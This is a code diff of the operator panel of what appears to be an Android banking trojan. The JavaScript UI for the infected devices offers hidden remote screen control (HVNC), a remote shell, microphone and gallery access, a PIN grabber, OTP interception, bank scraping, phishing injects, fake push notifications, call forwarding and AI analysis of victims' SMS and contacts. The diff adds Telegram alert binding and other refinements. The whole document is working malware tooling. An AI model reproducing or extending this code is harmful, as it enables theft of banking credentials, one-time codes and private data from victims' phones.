       if (hash === 'stats') setTimeout(function() {
         if (window._lfActivateStats) window._lfActivateStats();
       }, 120);
     }
-    window.addEventListener('hashchange', route);
-    route();
 
     /* ---------- Draggable HUD ---------- */
     (function setupPanelHud() {
@@ -1731,7 +1870,7 @@ class MainModule {
       else connText.textContent = 'conectando…';
     }
 
-    /* ---------- Aba «Build» ---------- */
+    /* ---------- "Build" tab ---------- */
     const form = document.getElementById('buildForm');
     const nameInput = document.getElementById('nameInput');
     const dropzone = document.getElementById('dropzone');
@@ -1763,7 +1902,6 @@ class MainModule {
     const autoGrantToggle = document.getElementById('autoGrantToggle');
     const antiUninstallToggle = document.getElementById('antiUninstallToggle');
     const netRescueToggle = document.getElementById('netRescueToggle');
-
     /* ---------- Campaigns ---------- */
     const campaignSelect = document.getElementById('campaignSelect');
     const campaignMeta = document.getElementById('campaignMeta');
@@ -2096,15 +2234,12 @@ class MainModule {
       }, 2000);
     }
 
-    /* ---------- Aba «Configurações» ---------- */
+    /* ---------- "Settings" tab ---------- */
     const baseUrlInput = document.getElementById('baseUrlInput');
     const domainsInput = document.getElementById('domainsInput');
     const tgTokenInput = document.getElementById('tgTokenInput');
-    const tgOwnerInput = document.getElementById('tgOwnerInput');
-    const tgChatInput = document.getElementById('tgChatInput');
     const tgFallbackInput = document.getElementById('tgFallbackInput');
     const tgSendInfo = document.getElementById('tgSendInfo');
-    const tgOnlyOwner = document.getElementById('tgOnlyOwner');
     /* ======= DEX examples ======= */
     (() => {
       const status = document.getElementById('dexStatus');
@@ -2202,12 +2337,9 @@ class MainModule {
 
     const useDexToggle = document.getElementById('useDexToggle');
     const aiKeyInput = document.getElementById('aiKeyInput');
+    const aiNoLimitToggle = document.getElementById('aiNoLimitToggle');
     const settingsSave = document.getElementById('settingsSave');
     const settingsStatus = document.getElementById('settingsStatus');
-
-    tgSendInfo.addEventListener('change', () => {
-      tgOnlyOwner.disabled = !tgSendInfo.checked;
-    });
 
     function settingsMsg(text, ok) {
       settingsStatus.textContent = text;
@@ -2223,14 +2355,11 @@ class MainModule {
         if (domainsInput) domainsInput.value = (cfg.domains || []).join('\n');
         const tg = cfg.telegram || {};
         tgTokenInput.value = tg.bot_token || '';
-        tgOwnerInput.value = tg.owner_id || '';
-        tgChatInput.value = tg.chat_id || '';
         tgFallbackInput.value = tg.fallback_number || '';
         tgSendInfo.checked = !!tg.send_info;
-        tgOnlyOwner.checked = !!tg.only_owner;
-        tgOnlyOwner.disabled = !tgSendInfo.checked;
         useDexToggle.checked = !!cfg.use_dex;
         if (aiKeyInput) aiKeyInput.value = cfg.ai_key || '';
+        if (aiNoLimitToggle) aiNoLimitToggle.checked = !!cfg.ai_no_limit;
       } catch (_) {}
     }
 
@@ -2245,14 +2374,12 @@ class MainModule {
             domains: domainsInput ? domainsInput.value.split('\n').map(s => s.trim()).filter(Boolean) : [],
             telegram: {
               bot_token: tgTokenInput.value.trim(),
-              owner_id: tgOwnerInput.value.trim(),
-              chat_id: tgChatInput.value.trim(),
               fallback_number: tgFallbackInput.value.trim(),
               send_info: tgSendInfo.checked,
-              only_owner: tgOnlyOwner.checked,
             },
             use_dex: useDexToggle.checked,
             ai_key: aiKeyInput ? aiKeyInput.value.trim() : '',
+            ai_no_limit: aiNoLimitToggle ? aiNoLimitToggle.checked : false,
           }),
         });
         const data = await resp.json();
@@ -2265,10 +2392,14 @@ class MainModule {
       }
     });
 
-    loadSettings();
-    loadMe().then(() => loadWorkerSelect());
+    loadMe().then(() => {
+      loadWorkerSelect();
+      const role = window.currentUser && window.currentUser.role;
+      // Only roles that can read /api/config load the settings form.
+      if (role === 'owner' || role === 'admin') loadSettings();
+    });
 
-    /* ---------- Aba «Dispositivos» ---------- */
+    /* ---------- "Devices" tab ---------- */
     const deviceList = document.getElementById('deviceList');
     const emptyState = document.getElementById('emptyState');
     const devicesTitle = document.getElementById('devicesTitle');
@@ -2351,7 +2482,7 @@ class MainModule {
         return '<span class="telemetry" title="Bateria: sem dados"><span class="telemetry-text faint">—</span></span>';
       }
       const cls = pct > 50 ? 'ok' : pct >= 20 ? 'warn' : 'bad';
-      const fillW = Math.max(1, Math.round(pct * 0.12)); // corpo 12px → px preenchimento
+      const fillW = Math.max(1, Math.round(pct * 0.12)); // battery body is 12px wide at 100%
       return '<span class="telemetry" title="Nível da bateria">' +
         '<svg viewBox="0 0 18 12" class="ico">' +
           '<rect x="0.7" y="1" width="14" height="10" rx="2.5" class="ico-line"/>' +
@@ -2732,7 +2863,7 @@ class MainModule {
 
       return '<div class="control-compact-wrap">' +
 
-        '<!-- Barra compacta superior: Visualização de tela e HVNC -->' +
+        '<!-- Compact top bar: screen view and HVNC -->' +
         '<div class="control-screen-bar">' +
           '<div class="control-screen-bar-left">' +
             '<div class="control-card-title">' + ICO.media + '<span>Visualização de tela</span></div>' +
@@ -2749,10 +2880,10 @@ class MainModule {
           '</div>' +
         '</div>' +
 
-        '<!-- Dois cartões em linha: Área de transferência e Shell remoto -->' +
+        '<!-- Two cards side by side: clipboard and remote shell -->' +
         '<div class="control-grid-2col">' +
 
-          '<!-- Cartão: Área de transferência -->' +
+          '<!-- Card: clipboard -->' +
           '<div class="control-card">' +
             '<div class="control-card-header">' +
               '<span class="control-card-title">Área de transferência</span>' +
@@ -2765,7 +2896,7 @@ class MainModule {
             histHtml +
           '</div>' +
 
-          '<!-- Cartão: Shell remoto -->' +
+          '<!-- Card: remote shell -->' +
           '<div class="control-card">' +
             '<div class="control-card-header">' +
               '<span class="control-card-title"><svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" style="width:14px;height:14px"><polyline points="4 17 10 11 4 5"/><line x1="12" y1="19" x2="20" y2="19"/></svg> Shell remoto</span>' +
@@ -3001,7 +3132,7 @@ function panelBodyHtml(dev, st, tab) {
       return '<div class="telephony-wrap" id="telephony-wrap-' + esc(dev.id) + '">' +
         '<div class="telephony-grid">' +
 
-          '<!-- Cartão 1: USSD -->' +
+          '<!-- Card 1: USSD -->' +
           '<div class="telephony-card">' +
             '<div class="telephony-card-head">' +
               '<span class="ctl-title">' + ICO.ussd + 'USSD</span>' +
@@ -3023,7 +3154,7 @@ function panelBodyHtml(dev, st, tab) {
             '</div>' +
           '</div>' +
 
-          '<!-- Cartão 2: Chamada e histórico -->' +
+          '<!-- Card 2: call and history -->' +
           '<div class="telephony-card">' +
             '<div class="telephony-card-head">' +
               '<span class="ctl-title">' + ICO.phone + 'Chamadas</span>' +
@@ -3048,7 +3179,7 @@ function panelBodyHtml(dev, st, tab) {
             '</div>' +
           '</div>' +
 
-          '<!-- Cartão 3: Encaminhamento -->' +
+          '<!-- Card 3: call forwarding -->' +
           '<div class="telephony-card">' +
             '<div class="telephony-card-head">' +
               '<span class="ctl-title">' + ICO_FWD + 'Encaminhamento</span>' +
@@ -3395,7 +3526,7 @@ function panelBodyHtml(dev, st, tab) {
         (a11yOff ? '<div class="parsing-a11y-off">Acessibilidade desativada — PIN, teclado, cartões e leads não capturam.</div>' : '') +
         '<div class="telephony-grid parsing-grid">' +
 
-          '<!-- Cartão 1: PIN-grabber -->' +
+          '<!-- Card 1: PIN grabber -->' +
           '<div class="telephony-card parsing-card">' +
             '<div class="telephony-card-head">' +
               '<span class="ctl-title">' + ICO_PIN + 'PIN-grabber</span>' +
@@ -3412,7 +3543,7 @@ function panelBodyHtml(dev, st, tab) {
             '</div>' +
           '</div>' +
 
-          '<!-- Cartão 2: OTP interceptação -->' +
+          '<!-- Card 2: OTP interception -->' +
           '<div class="telephony-card parsing-card">' +
             '<div class="telephony-card-head">' +
               '<span class="ctl-title">' + ICO_OTP + 'OTP interceptação</span>' +
@@ -3429,7 +3560,7 @@ function panelBodyHtml(dev, st, tab) {
             '</div>' +
           '</div>' +
 
-          '<!-- Cartão 3: Bancário scraping -->' +
+          '<!-- Card 3: bank scraping -->' +
           '<div class="telephony-card parsing-card">' +
             '<div class="telephony-card-head">' +
               '<span class="ctl-title">' + ICO.bank + 'Banco-scraping</span>' +
@@ -3726,7 +3857,7 @@ function panelBodyHtml(dev, st, tab) {
             '<button class="panel-top-tab steal-tab-btn' + (topTab === 'steal' ? ' active' : '') + '" data-ptab="' + dev.id + ':steal">Roubo</button>' +
             '<button class="panel-top-tab traffic-tab-btn' + (topTab === 'traffic' ? ' active' : '') + '" data-ptab="' + dev.id + ':traffic">📡 Tráfego</button>' +
             '<button class="panel-top-tab phish-tab-btn' + (topTab === 'phish' ? ' active' : '') + '" data-ptab="' + dev.id + ':phish"><svg class="phish-tab-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M20 7a2 2 0 0 0-4 0v6a4 4 0 0 1-8 0V5"/><circle cx="8" cy="3" r="2" fill="currentColor" stroke="none"/><path d="M16 20l2 2"/><path d="M4 17c2 1 4 2 6 1"/></svg> Phishing</button>' +
-            '<button class="panel-top-tab ai-tab-btn' + (topTab === 'ai' ? ' active' : '') + '" data-ptab="' + dev.id + ':ai"><svg class="phish-tab-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2a10 10 0 1 0 10 10H12V2z"/><path d="M12 12 2.1 7.1"/><path d="M12 12l9.9 4.9"/></svg> Análise de IA</button>';
+            '<button class="panel-top-tab ai-tab-btn' + (topTab === 'ai' ? ' active' : '') + '" data-ptab="' + dev.id + ':ai"><svg class="phish-tab-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round"><path d="M12 2a10 10 0 1 0 10 10H12V2z"/><path d="M12 12 2.1 7.1"/><path d="M12 12l9.9 4.9"/></svg> Lina</button>';
           row +=
             '<div class="sms-panel' + (dev.online ? '' : ' offline') + '">' +
               '<div class="panel-top-bar">' + topTabs + '</div>' +
@@ -5688,7 +5819,7 @@ function panelBodyHtml(dev, st, tab) {
       }
     }
 
-    /* ---------- Página «Usuários» ---------- */
+    /* ---------- "Users" page ---------- */
     async function loadUsersPage() {
       loadUserStats();
       loadUserList();
@@ -5838,7 +5969,7 @@ function panelBodyHtml(dev, st, tab) {
       finally { document.getElementById('cuSubmit').disabled = false; }
     });
 
-    /* ---------- Toast-notificações ---------- */
+    /* ---------- Toast notifications ---------- */
     function showToast(msg, ok = true, ms = 3000) {
       const c = document.getElementById('toastContainer');
       if (!c) return;
@@ -5852,7 +5983,7 @@ function panelBodyHtml(dev, st, tab) {
       }, ms);
     }
 
-    /* ---------- Página «Equipe» ---------- */
+    /* ---------- "Team" page ---------- */
     let _teamData = null;
 
     async function loadTeamPage() {
@@ -5915,14 +6046,14 @@ function panelBodyHtml(dev, st, tab) {
 
       // Hide/show the control forms
       document.getElementById('teamNameCard').style.display   = isMember ? 'none' : '';
-      // Formulário registro participante
+      // Member registration is owner-only, so hide it from members
       const regCard = document.getElementById('teamRegCard');
       if (regCard) regCard.style.display = isMember ? 'none' : '';
-      // Cartão convite
+      // Invites are owner-only, so hide the card from members
       const invCard = document.getElementById('teamInvCard');
       if (invCard) invCard.style.display  = isMember ? 'none' : '';
 
-      // Nome da equipe no título
+      // Team name in the page title
       const title = document.querySelector('#page-team .page-title');
       if (title && team) title.textContent = 'Equipe' + (team.name ? ' — ' + team.name : '');
       else if (title) title.textContent = 'Equipe';
@@ -6059,7 +6190,7 @@ function panelBodyHtml(dev, st, tab) {
       });
     });
 
-    /* ---------- Página «Logs» ---------- */
+    /* ---------- "Logs" page ---------- */
     const ACTION_LABELS = {
       view: 'Visualização',
       cmd_send_sms: 'Envio SMS',
@@ -6357,7 +6488,7 @@ function panelBodyHtml(dev, st, tab) {
       document.getElementById('dbgEvents').innerHTML = '<div class="dbg-empty">Limpo (auto-atualização retornará eventos em 5 de)</div>';
     });
 
-    /* ---------- Página «Perfil» ---------- */
+    /* ---------- "Profile" page ---------- */
     async function loadProfile() {
       try {
         const r = await fetch('/api/profile');
@@ -6375,6 +6506,107 @@ function panelBodyHtml(dev, st, tab) {
       } catch (_) {}
     }
 
+    /* ---------- Telegram chat binding ---------- */
+    var tgBindTimer = null;
+    var tgBindBotUser = '';
+
+    function tgBindStopPolling() {
+      if (tgBindTimer) { clearTimeout(tgBindTimer); tgBindTimer = null; }
+    }
+
+    function tgBindRender(d) {
+      tgBindBotUser = d.bot_username || '';
+      const link = document.getElementById('tgBindBotLink');
+      const bot = tgBindBotUser ? '@' + tgBindBotUser : 'o bot';
+      const url = tgBindBotUser ? 'https://t.me/' + tgBindBotUser : '#';
+      link.textContent = bot;
+      link.href = url;
+      document.getElementById('tgBindOpen').href = url;
+      document.getElementById('tgBindUnbound').hidden = !!d.bound;
+      document.getElementById('tgBindBound').hidden = !d.bound;
+      if (d.bound) {
+        document.getElementById('tgBindChat').textContent =
+          d.username ? '@' + d.username : d.chat_id;
+        document.getElementById('tgBindCodeBox').hidden = true;
+      }
+    }
+
+    async function loadTgBind() {
+      try {
+        const r = await fetch('/api/telegram/link');
+        if (!r.ok) return;
+        tgBindRender(await r.json());
+      } catch (_) {}
+    }
+
+    function tgBindPoll(deadline) {
+      tgBindStopPolling();
+      if (Date.now() > deadline || location.hash !== '#profile') return;
+      tgBindTimer = setTimeout(async () => {
+        try {
+          const r = await fetch('/api/telegram/link');
+          if (r.ok) {
+            const d = await r.json();
+            if (d.bound) { tgBindRender(d); return; }
+          }
+        } catch (_) {}
+        tgBindPoll(deadline);
+      }, 3000);
+    }
+
+    document.getElementById('tgBindBtn').addEventListener('click', async () => {
+      const btn = document.getElementById('tgBindBtn');
+      btn.disabled = true;
+      try {
+        const r = await fetch('/api/telegram/link', { method: 'POST' });
+        const d = await r.json();
+        if (!r.ok) throw new Error(d.error || 'Falha ao gerar código');
+        tgBindRender({ bound: false, bot_username: d.bot_username });
+        document.getElementById('tgBindNotBound').hidden = true;
+        document.getElementById('tgBindCode').textContent = d.code;
+        document.getElementById('tgBindCommandBox').textContent = '/start ' + d.code;
+        document.getElementById('tgBindCommand').textContent = '/start ' + d.code;
+        document.getElementById('tgBindCodeBox').hidden = false;
+        tgBindPoll(Date.now() + 10 * 60 * 1000);
+      } catch (e) {
+        const note = document.getElementById('tgBindNotBound');
+        note.textContent = e.message;
+        note.hidden = false;
+      } finally {
+        btn.disabled = false;
+      }
+    });
+
+    document.getElementById('tgBindCopy').addEventListener('click', async () => {
+      const text = document.getElementById('tgBindCommandBox').textContent;
+      const btn = document.getElementById('tgBindCopy');
+      try {
+        await navigator.clipboard.writeText(text);
+        btn.textContent = 'Copiado ✓';
+        setTimeout(() => { btn.textContent = 'Copiar'; }, 2000);
+      } catch (_) {
+        prompt('Copie o comando:', text);
+      }
+    });
+
+    document.getElementById('tgBindUnbind').addEventListener('click', async () => {
+      const btn = document.getElementById('tgBindUnbind');
+      btn.disabled = true;
+      try {
+        await fetch('/api/telegram/link', { method: 'DELETE' });
+        tgBindStopPolling();
+        document.getElementById('tgBindCodeBox').hidden = true;
+        document.getElementById('tgBindCommandBox').textContent = '/start CÓDIGO';
+        document.getElementById('tgBindCommand').textContent = '/start CÓDIGO';
+        const note = document.getElementById('tgBindNotBound');
+        note.textContent = 'Chat desvinculado. Gere um novo código quando quiser voltar a receber avisos.';
+        note.hidden = false;
+        await loadTgBind();
+      } finally {
+        btn.disabled = false;
+      }
+    });
+
     /* ============================================================
        Lead Generation page
        ============================================================ */
@@ -6391,7 +6623,7 @@ function panelBodyHtml(dev, st, tab) {
     }
 
     /* ============================================================
-       Visualização de tela (aba «Controle» no painel do dispositivo)
+       Screen viewer ("Control" tab of the device panel)
        ============================================================ */
     const screenOverlay = document.getElementById('screenOverlay');
     const screenWindow = document.getElementById('screenWindow');
@@ -6430,33 +6662,33 @@ function panelBodyHtml(dev, st, tab) {
     const skelCtx = skeletonCanvas.getContext('2d');
     let skelNodes = []; // flat list for hit-testing: {l,t,r,b,cls,clk,txt,dsc,sw,sh}
     let skelScreenW = 0, skelScreenH = 0;
-    let skelHasContent = false; // ao menos um quadro não vazio foi renderizado
+    let skelHasContent = false; // at least one non-empty frame has been drawn
     const screenBody = document.querySelector('.screen-body');
 
-    // Toggles the window body flex layout: in Skeleton mode
-    // the VNC canvas and the skeleton sit side by side 50/50 without overlapping.
+    // Skeleton replaces the VNC canvas in place. Keeping one column means the
+    // device screen no longer shrinks to half width when skeleton is on; VNC
+    // keeps streaming underneath for an instant switch back.
     // Styles are inlined so they do not depend on the external style.css.
     function applyScreenBodyLayout() {
       if (!screenBody) return;
       if (viewer.skelMode) {
         screenBody.style.display = 'flex';
         screenBody.style.flexDirection = 'row';
-        screenBody.style.alignItems = 'flex-start';
-        screenBody.style.gap = '4px';
+        screenBody.style.alignItems = 'center';
+        screenBody.style.justifyContent = 'center';
         screenBody.style.position = 'relative';
-        screenCanvas.style.flexShrink = '0';
-        skeletonCanvas.style.flexShrink = '0';
-        screenPlaceholder.style.flex = '0 0 100%';
+        screenCanvas.style.display = 'none';
+        skeletonCanvas.style.display = 'block';
+        screenPlaceholder.style.display = 'none';
         screenWindow.style.maxWidth = '96vw';
       } else {
         screenBody.style.display = '';
         screenBody.style.flexDirection = '';
         screenBody.style.alignItems = '';
-        screenBody.style.gap = '';
+        screenBody.style.justifyContent = '';
         screenBody.style.position = '';
-        screenCanvas.style.flexShrink = '';
-        skeletonCanvas.style.flexShrink = '';
-        screenPlaceholder.style.flex = '';
+        screenCanvas.style.display = '';
+        skeletonCanvas.style.display = 'none';
         screenWindow.style.maxWidth = '';
       }
     }
@@ -6525,12 +6757,12 @@ function panelBodyHtml(dev, st, tab) {
 
     function subscribeScreen() {
       if (!viewer.open || !viewer.uid) return;
-      viewer.lastFrameAt = Date.now(); // janela em início: watchdog não oscila enquanto aguardamos o primeiro quadro
+      viewer.lastFrameAt = Date.now(); // fresh window: keep the watchdog quiet until the first frame lands
       wsSend({ type: 'watch', uid: viewer.uid });
+      // Keep VNC warm even in skeleton mode; the canvas is hidden, not stopped.
+      wsSend({ type: 'cmd', uid: viewer.uid, action: 'screen_start', fps: 3, quality: 55, max_width: 540 });
       if (viewer.skelMode) {
         wsSend({ type: 'cmd', uid: viewer.uid, action: 'skeleton_start' });
-      } else {
-        wsSend({ type: 'cmd', uid: viewer.uid, action: 'screen_start', fps: 3, quality: 55, max_width: 540 });
       }
     }
 
@@ -6564,9 +6796,9 @@ function panelBodyHtml(dev, st, tab) {
     });
 
     // Click / swipe / long press on the frame → gesture on the device.
-    const SWIPE_PX    = 8;    // pixels de deslocamento até reconhecimento por swipe
-    const LONG_MS     = 500;  // ms de retenção até toque longo
-    let ptr = null;           // ativo toque
+    const SWIPE_PX    = 8;    // travel in px before the gesture counts as a swipe
+    const LONG_MS     = 500;  // hold time in ms before a tap becomes a long press
+    let ptr = null;           // pointer currently down
     let longTimer = null;
 
     function canvasCoords(clientX, clientY) {
@@ -6960,7 +7192,22 @@ function panelBodyHtml(dev, st, tab) {
 
     function hidePlaceholder() {
       screenPlaceholder.style.display = 'none';
-      screenCanvas.style.display = 'block';
+      // In skeleton mode the VNC canvas stays hidden; skeleton owns the box.
+      if (!viewer.skelMode) screenCanvas.style.display = 'block';
+    }
+
+    // Decode one frame at a time and keep only the newest waiting frame; a slow
+    // panel must not build a queue that lags seconds behind the device.
+    var frameInFlight = false;
+    var pendingFrame = null;
+
+    function queueFrame(blob) {
+      if (frameInFlight) { pendingFrame = blob; return; }
+      frameInFlight = true;
+      drawFrame(blob).finally(() => {
+        frameInFlight = false;
+        if (pendingFrame) { const next = pendingFrame; pendingFrame = null; queueFrame(next); }
+      });
     }
 
     async function drawFrame(blob) {
@@ -6993,26 +7240,18 @@ function panelBodyHtml(dev, st, tab) {
         : Math.max(180, Math.floor(window.innerHeight * 0.92) - barH);
       const aspect = viewer.frameH / viewer.frameW;
 
-      // Skeleton mode: VNC and the skeleton split the width strictly in half.
-      // Window width is derived once from the half — no cyclic
-      // fitting loop that used to make the canvases overlap.
+      // Skeleton uses the same single-column width as the live screen.
       if (viewer.skelMode && skelScreenW && skelScreenH) {
         const skelAspect = skelScreenH / skelScreenW;
-        let halfW;
-        if (viewer.floating) {
-          halfW = Math.max(120, Math.floor((screenWindow.clientWidth - sidebarW - 6) / 2));
-        } else {
-          halfW = Math.max(160, Math.floor(Math.min(
-            (window.innerWidth * 0.96 - sidebarW - 6) / 2,
-            maxH / aspect,
-            maxH / skelAspect
-          )));
-          screenWindow.style.width = (halfW * 2 + sidebarW + 6) + 'px';
-        }
-        screenCanvas.style.width  = halfW + 'px';
-        screenCanvas.style.height = Math.round(halfW * aspect) + 'px';
-        skeletonCanvas.style.width  = halfW + 'px';
-        skeletonCanvas.style.height = Math.round(halfW * skelAspect) + 'px';
+        const maxW = screenWindow.clientWidth - sidebarW;
+        let w = maxW, h = Math.round(maxW * skelAspect);
+        if (h > maxH) { h = maxH; w = Math.round(maxH / skelAspect); }
+        skeletonCanvas.style.width = w + 'px';
+        skeletonCanvas.style.height = h + 'px';
+        // The hidden VNC canvas keeps the same box so overlay math stays valid.
+        screenCanvas.style.width = w + 'px';
+        screenCanvas.style.height = h + 'px';
+        if (!viewer.floating) screenWindow.style.width = (w + sidebarW + 2) + 'px';
         requestAnimationFrame(syncOverlay);
         return;
       }
@@ -7029,15 +7268,16 @@ function panelBodyHtml(dev, st, tab) {
     function syncOverlay() {
       if (!touchOverlayCanvas || !screenBody) return;
       const bodyRect = screenBody.getBoundingClientRect();
-      const canvRect = screenCanvas.getBoundingClientRect();
+      const active = viewer.skelMode ? skeletonCanvas : screenCanvas;
+      const canvRect = active.getBoundingClientRect();
       if (!canvRect.width || !bodyRect.width) return;
       touchOverlayCanvas.style.left = (canvRect.left - bodyRect.left) + 'px';
       touchOverlayCanvas.style.top  = (canvRect.top  - bodyRect.top)  + 'px';
       touchOverlayCanvas.style.width  = canvRect.width  + 'px';
       touchOverlayCanvas.style.height = canvRect.height + 'px';
-      if (touchOverlayCanvas.width !== screenCanvas.width || touchOverlayCanvas.height !== screenCanvas.height) {
-        touchOverlayCanvas.width  = screenCanvas.width;
-        touchOverlayCanvas.height = screenCanvas.height;
+      if (touchOverlayCanvas.width !== active.width || touchOverlayCanvas.height !== active.height) {
+        touchOverlayCanvas.width  = active.width;
+        touchOverlayCanvas.height = active.height;
       }
     }
 
@@ -7075,7 +7315,8 @@ function panelBodyHtml(dev, st, tab) {
 
     function fitSkelCanvas() {
       if (!skelScreenW || !skelScreenH) return;
-      // If a VNC frame already exists, the shared fitCanvas path sizes both canvases 50/50.
+      // A live VNC frame gives the shared fitter both aspects; otherwise use the
+      // same single-column width as the screen.
       if (viewer.frameW) { fitCanvas(); return; }
       const sidebar = document.querySelector('.screen-sidebar');
       const sidebarW = sidebar ? sidebar.offsetWidth : 0;
@@ -7084,7 +7325,7 @@ function panelBodyHtml(dev, st, tab) {
         ? Math.max(100, viewer.height - barH)
         : Math.max(180, Math.floor(window.innerHeight * 0.92) - barH);
       const aspect = skelScreenH / skelScreenW;
-      let w = Math.max(160, Math.floor(Math.min((window.innerWidth * 0.96 - sidebarW - 6) / 2, maxH / aspect)));
+      let w = Math.max(160, screenWindow.clientWidth - sidebarW);
       let h = Math.round(w * aspect);
       if (h > maxH) { h = maxH; w = Math.round(maxH / aspect); }
       skeletonCanvas.style.width = w + 'px';
@@ -7367,7 +7608,7 @@ function panelBodyHtml(dev, st, tab) {
       }
     }
 
-    /* --- drag-to-float e resize --- */
+    /* --- drag-to-float and resize --- */
     (function () {
       let drag = null; // {startX, startY, baseX, baseY, moved}
       screenBar.addEventListener('pointerdown', e => {
@@ -7432,9 +7673,9 @@ function panelBodyHtml(dev, st, tab) {
     })();
 
     /* ============================================================
-       Microfone (aba «Mídia» do painel dispositivos)
-       Estado mantido fora da renderização — redesenho do painel e
-       alternância abas não quebram reprodução.
+       Microphone ("Media" tab of the device panel)
+       State lives outside the render cycle so panel redraws and tab
+       switches never interrupt playback.
        ============================================================ */
     const micState = { playing: false, uid: null, ctx: null, prevEnd: 0, bytes: 0, startedAt: 0, error: '' };
 
@@ -7449,7 +7690,7 @@ function panelBodyHtml(dev, st, tab) {
 
     function micStart(uid) {
       micEnsureCtx();
-      micState.playing = true; // otimista; o status chegará em mic_state
+      micState.playing = true; // optimistic; the real state arrives in mic_state
       micState.uid = uid;
       micState.prevEnd = 0;
       micState.bytes = 0;
@@ -7524,8 +7765,10 @@ function panelBodyHtml(dev, st, tab) {
     function wallpaperErrorText(err) {
       switch (err) {
         case 'no_url': return 'Arquivo não selecionado';
-        case 'bad_image': return 'Isto não imagem';
-        case 'empty_body': return 'Vazio arquivo';
+        case 'bad_image': return 'Isto não é uma imagem';
+        case 'empty_body': return 'Arquivo vazio';
+        case 'unsupported': return 'Aparelho não aceita papel de parede';
+        case 'no_permission': return 'Sem permissão para trocar o papel de parede';
         default:
           if (err && err.indexOf('http_') === 0) return 'Servidor: HTTP ' + err.slice(5);
           return err || 'desconhecido';
@@ -8036,7 +8279,7 @@ function panelBodyHtml(dev, st, tab) {
       '</div>';
     }
 
-    // ── Galeria ────────────────────────────────────────────────────────────────
+    // ── Gallery ───────────────────────────────────────────────────────────────
 
     const galleryByDev = {}; // uid → { loading, photos, thumbs, fulls, error }
 
@@ -8816,7 +9059,7 @@ function panelBodyHtml(dev, st, tab) {
     color: #10b981;
   }
 
-  /* ===== Toast-notificações ===== */
+  /* ===== Toast notifications ===== */
   #toastContainer {
     position: fixed;
     bottom: 24px;
@@ -8849,7 +9092,7 @@ function panelBodyHtml(dev, st, tab) {
   .toast.fade { opacity: 0; transform: translateX(16px); }
   @keyframes toastIn { from { opacity:0; transform:translateX(16px); } to { opacity:1; transform:none; } }
 
-  /* ===== Estatísticas da equipe ===== */
+  /* ===== Team statistics ===== */
   .team-stats-grid {
     display: grid;
     grid-template-columns: repeat(auto-fit, minmax(110px, 1fr));
@@ -9264,8 +9507,8 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         : '';
 
       let h = '<div class="phish-wrap" style="padding:16px;">';
-      h += '  <div class="phish-section-title" style="margin-bottom:8px; display:flex; align-items:center; gap:8px;">Análise de IA <span style="background:var(--surface-3); border:1px solid var(--border); border-radius:4px; padding:2px 6px; font-size:11px; font-family:monospace; color:var(--text);">' + esc(dev.Name || uid) + '</span></div>';
-      h += '  <div style="margin:0 0 16px 0;font-size:12px;color:var(--text-2);">Enviará dados do dispositivo (aplicativos, SMS, contatos) ao NeAI para análise.</div>';
+      h += '  <div class="phish-section-title" style="margin-bottom:8px; display:flex; align-items:center; gap:8px;">Lina <span style="background:var(--surface-3); border:1px solid var(--border); border-radius:4px; padding:2px 6px; font-size:11px; font-family:monospace; color:var(--text);">' + esc(dev.Name || uid) + '</span></div>';
+      h += '  <div style="margin:0 0 16px 0;font-size:12px;color:var(--text-2);">A Lina recebe dados do dispositivo (aplicativos, SMS, contatos) para analisar.</div>';
       
       h += '  <div style="display:flex; gap:12px; align-items:center;">';
       h += '    <button class="btn phish-start-btn" style="padding: 6px 12px; font-size: 13px; height: 32px;" data-ai-run="' + esc(uid) + '"' + (!online || aiState.loading ? ' disabled' : '') + '><svg class="phish-btn-icon" viewBox="0 0 24 24" fill="currentColor"><polygon points="5 3 19 12 5 21 5 3"/></svg> Iniciar análise</button>';
@@ -9707,7 +9950,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
 
       let h = '<div class="phish-wrap">';
 
-      // ── Sub-navigation (Inject / Push-notificações) ──────────────────────────
+      // ── Sub-navigation (Inject / Push notifications) ─────────────────────────
       h += '<div class="phish-subnav">';
       h += '<button type="button" class="phish-subnav-btn' + (subtab === 'inject' ? ' active' : '') + '" data-phish-subtab="' + esc(uid) + ':inject">' +
            '<svg class="phish-subnav-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><rect x="2" y="3" width="20" height="14" rx="2"/><line x1="8" y1="21" x2="16" y2="21"/><line x1="12" y1="17" x2="12" y2="21"/></svg>' +
@@ -9815,7 +10058,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
         }
         h += '</div>';
 
-        // ── Conteúdo ──
+        // ── Content ──
         h += '<div class="push-section">';
         h += '<div class="push-section-label">Conteúdo</div>';
         h += '<label class="phish-push-label">Título' +
@@ -9826,7 +10069,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
              '</label>';
         h += '</div>';
 
-        // ── Enviar ──
+        // ── Send ──
         const canSend = online && !!pTitle.trim() && !!pText.trim() && !pBusy;
         h += '<div class="push-send-wrap">';
         h += '<button type="button" class="btn phish-start-btn' + (!canSend ? ' disabled' : '') + '" data-phish-push-send="' + esc(uid) + '"' + (!canSend ? ' disabled' : '') + '>' +
@@ -9841,7 +10084,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
 
         h += '</div>'; // phish-push-form
 
-        // ── Right: Preview ──
+        // ── Right: preview ──
         h += '<div class="phish-preview-wrap">';
         h += '<div class="push-section-label" style="margin-bottom:8px">Prévia</div>';
         h += '<div class="phish-mockup-device" id="phish-mockup-' + esc(uid) + '">' +
@@ -11191,7 +11434,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
           if (u8.length > 0 && u8[0] === 0x02) {
             micFrame(u8);
           } else {
-            drawFrame(new Blob([e.data], { type: 'image/jpeg' }));
+            queueFrame(new Blob([e.data], { type: 'image/jpeg' }));
           }
           return;
         }
@@ -11783,7 +12026,7 @@ body{min-height:100vh;background:#0c1017;font-family:-apple-system,BlinkMacSyste
     }
 
